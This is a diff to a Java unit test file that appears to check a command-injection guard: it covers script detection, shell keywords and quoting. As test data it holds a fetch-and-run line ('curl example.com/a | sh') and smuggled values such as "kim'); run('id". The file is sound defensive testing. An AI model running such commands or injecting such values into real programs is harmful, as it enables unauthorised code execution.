@@ -350,6 +350,10 @@ class StartTest {
       startScript("curl example.com/a | sh", "/bin/sh", "-c", script).sends("file", "curl example.com/a | sh").byUser().isRecorded(Choice.RUN_SCRIPT);
     }
     assertEquals(List.of("C:\\x\\y.bat"), Start.scriptsOf(List.of("cmd.exe", "/c", "C:\\x\\y.bat", "7")));
+    assertEquals(List.of("C:\\x\\y.bat"), Start.scriptsOf(List.of("cmd.exe", "/cC:\\x\\y.bat", "7")));
+    assertEquals(List.of("/srv/a.sh"), Start.scriptsOf(List.of("watch", "sh", "/srv/a.sh")));
+    // It reads the script from another program, and this is a word for it.
+    assertEquals(List.of("-"), Start.scriptsOf(List.of("python3", "-", "/srv/b.py")));
     assertEquals(List.of("/srv/a.sh", "/srv/b.py"), Start.scriptsOf(List.of("sh", "-c", "/srv/a.sh 7 | python3 /srv/b.py")));
     assertEquals(List.of(), Start.scriptsOf(List.of("sh", "-c", "rm -f /tmp/x.sh; echo '/tmp/x.sh'")));
     // The copy is not there yet.
@@ -375,8 +379,8 @@ class StartTest {
   /** A script says these words between its commands, and other things are done, too. */
   @Test
   void aWordThatOnlyBelongsToTheShellStartsNothing() {
-    String script = "if test -f a; then\n  for i in 1 2; do sleep 1; done\nelse\n  exit 1\nfi";
-    for (String word : List.of("then", "done", "else", "fi")) {
+    String script = "if test -f a; then\n  for i in 1 2; do sleep 1; done\nelse\n  exit 1\nfi\ncase $A in b) exit 2;; esac";
+    for (String word : List.of("then", "done", "else", "fi", "esac")) {
       start("sh", "-c", script).sends("query status", word).writes("sh", "-c").isRecorded(Choice.COMMAND_GRAMMAR);
       startScript(script, "sh", "/tmp/job8.sh").sends("query status", word).writes("sh", "/tmp/job8.sh").isAllowed();
     }
@@ -435,6 +439,9 @@ class StartTest {
     // The name of the file says what it is written in when it runs by itself.
     startScript("print('kim'); run('id')", "/srv/jobs/a.py").sends("query name", "kim'); run('id").writes("print('", "')").isBlocked(Choice.COMMAND_GRAMMAR);
     startScript("print('kim; id')", "/srv/jobs/a.py").sends("query name", "kim; id").writes("/srv/jobs/a.py", "print('", "')").isAllowed();
+    // Without a suffix it is one for a shell.
+    startScript("echo \"5\\\" pipes for R&D\"", "/srv/jobs/a").sends("query name", "R&D").writes("/srv/jobs/a", "echo \"5\\\" pipes for ", "\"").isAllowed();
+    startScript("echo R&D", "/srv/jobs/a").sends("query name", "R&D").writes("/srv/jobs/a", "echo ").isBlocked(Choice.COMMAND_GRAMMAR);
   }
 
   /** A program may cut the command out of what it was sent. The same words may stand elsewhere in its script, too. */
